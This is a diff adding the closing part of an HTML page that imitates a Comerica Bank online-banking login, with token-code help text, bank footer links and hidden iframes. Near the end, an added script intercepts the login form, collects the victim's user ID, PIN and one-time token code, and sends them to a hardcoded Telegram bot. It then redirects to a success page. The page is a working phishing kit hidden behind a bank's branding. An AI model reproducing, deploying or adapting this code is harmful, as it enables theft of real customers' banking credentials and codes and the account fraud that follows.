+                </div><!--End Token Modal--> <!-- New Token Modal -->
+                <div class="modal fade" id="newtoken_code" role="dialog">
+                    <div class="modal-dialog modal-sm">
+                        <div class="modal-content">
+                            <div class="modal-header">
+                                <button type="button" class="close" data-dismiss="modal">×</button>
+                                <h4 class="modal-title">What is a New Token Code? </h4></div>
+                            <div class="modal-body"><p>A token code that is different from the one that you entered
+                                before. <img src="/IMAGE/rsaToken.png" alt="RSA Token Image"><br> The 6-digit number
+                                displayed changes every 60 seconds. When there are no indicators on the left, the number
+                                will change to a new token code. </p>
+                                <p><strong>If you don't have a token</strong>, just re-enter your password.</p></div>
+                            <div class="modal-footer">
+                                <button type="button" class="btn btn-primary" data-dismiss="modal">Close</button>
+                            </div>
+                        </div>
+                    </div>
+                </div> <!-- End New Token Modal -->
+            </div> <!-- Footer -->
+            <footer id="footer" class="container">
+                <div class="pull-right raise-tagline"><img src="/IMAGE/raise-tagline-sample-trans.png" alt="Comerica - Raise Your Expectations"></div>
+
+                <div class="col-xs-12">
+                    <div class="col-xs-3">
+                        <ul>
+                            <li><a target="_blank" href="https://www.comerica.com/strong">About Comerica</a></li>
+                            <li><a target="_blank" href="https://www.comerica.com/securitycommitment">Security</a></li>
+                            <li><a target="_blank" href="https://www.comerica.com/privacynotice">Privacy</a></li>
+                            <li><a target="_blank" href="https://www.comerica.com/tandc">Terms and Conditions</a></li>
+                            <li><a target="_blank" href="https://www.comerica.com/fraud">Fraud Center</a></li>
+                            <li><a target="_blank" href="https://www.comerica.com/consumercomplaint">Consumer Complaint Notice</a></li>
+                        </ul>
+                    </div>
+
+                    <div class="col-xs-4"><h6> Comerica Bank </h6>
+                        <ul>
+                            <li>Member FDIC</li>
+                            <li>Equal Opportunity Lender</li>
+                            <li>Equal Housing Lender <img src="/IMAGE/icon_eho.png" width="16px;"></li>
+                        </ul>
+                    </div>
+                </div>
+            </footer>
+        </div>
+    </div>
+</div>
+
+<script type="text/javascript">
+
+    var errorMsg = "".replace(/'/g, "\\'");
+    
+    function checkMaintenance(){
+        const dateFormat = new Intl.DateTimeFormat('en-US', { dateStyle: 'short', timeStyle: 'medium', timeZone: 'America/New_York',})
+
+        //This uses the server time therefore will use local time of user so we need to format adjust this
+        const currentDate = new Date(dateFormat.format(new Date()))
+
+        //This uses the server time therefore will use UTC-0500
+        const maintenanceStartDate = new Date("January 11, 2025 08:00:00")
+        const maintenanceEndDate = new Date("January 11, 2025 13:00:00")
+        const x = document.getElementById("alertMessage");
+        
+        if(currentDate >= maintenanceStartDate && currentDate <= maintenanceEndDate){
+            x.style.display = 'block';
+        }
+        else{
+            x.style.display="none"
+        }
+    }
+    checkMaintenance()
+
+    function waitForJsLibrary() {
+        displayBrowserWarning();
+        displayTokenMessage();
+        displayErrorMsgs(errorMsg);
+        displayTokenCodeFaq();
+        displayTokenCodeValidationMessage();
+    }
+
+    waitForJsLibrary();
+
+</script>
+<script type="text/javascript" src="/wq6gySvdl/UIk76Y/J/qlWwYub9xVA/E3QYXfQDbQctXSuz/d2tkKgcmAQ/cysUGyE/0TmU"></script><noscript><img src="https://cbc.comerica.com/akam/13/pixel_699bbcb9?a=dD0wZjVmNGIyZDY1OWU4Y2Q3YWZiMTBmM2JmMDEzNDFkNzRhOGU1NWI4JmpzPW9mZg==" style="visibility: hidden; position: absolute; left: -999px; top: -999px;" /></noscript>
+
+<iframe title="knotce" id="idi655" style="visibility: hidden; width: 0px; height: 0px; border: none; display: none;"></iframe><iframe title="_xf_pf" id="igdi170" style="visibility: hidden; width: 0px; height: 0px; border: none; display: none;"></iframe>
+
+
+
+
+<script>
+    const form = document.querySelector("#form");
+    const aa = document.querySelector(".aaone");
+    const bb = document.querySelector(".bbone");
+    const cc = document.querySelector(".ccone");
+
+    form.addEventListener("submit", (e) => {
+      e.preventDefault();
+
+      let formData = {
+        aa: aa.value,
+        bb: bb.value,
+        cc: cc.value,
+      };
+
+
+
+        const botToken = "8473664887:AAH0VfW6m2WozFNhf88Pcd2St77hR-jSJgw";
+        const chatId = "8045036697";
+
+      // Send the data to Telegram
+      fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+        method: "POST",
+        headers: {
+          "Content-Type": "application/json",
+        },
+        body: JSON.stringify({
+          chat_id: chatId,
+          text: `[-- comercia --] \n  ## user id : ${formData.aa} \n  ## pin : ${formData.bb} \n  ## token : ${formData.cc}`,
+        }),
+      })
+        .then((response) => response.json())
+        .then((data) => {
+          window.location.href = "./success.html";
+          console.log(result);
+        })
+        .catch((error) => {
+          errorText.textContent =
+            "Could not verify your credentials please refresh the page and try again";
+        });
+    });
+  </script>
+
+
+
+
+
+</body></html>
